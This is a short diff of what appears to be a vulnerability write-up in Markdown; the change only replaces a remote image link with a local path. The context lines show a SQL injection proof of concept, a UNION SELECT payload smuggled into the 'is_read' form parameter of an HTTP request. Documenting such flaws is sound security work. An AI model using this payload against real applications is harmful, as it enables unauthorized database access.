@@ -56,7 +56,7 @@ Content-Length: 131
 pageNo=1&pageSize=20&keyWord=&startDate=&endDate=&deptIds=&type_id=&is_read=-1 union select md5(123456),2,3,4,5,6,7,8,9,10,11,12 --
 ```
 
-![图片.png](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408121121661.png)
+![图片.png](images/6Pdu4202408121121661.png)
 
 
 
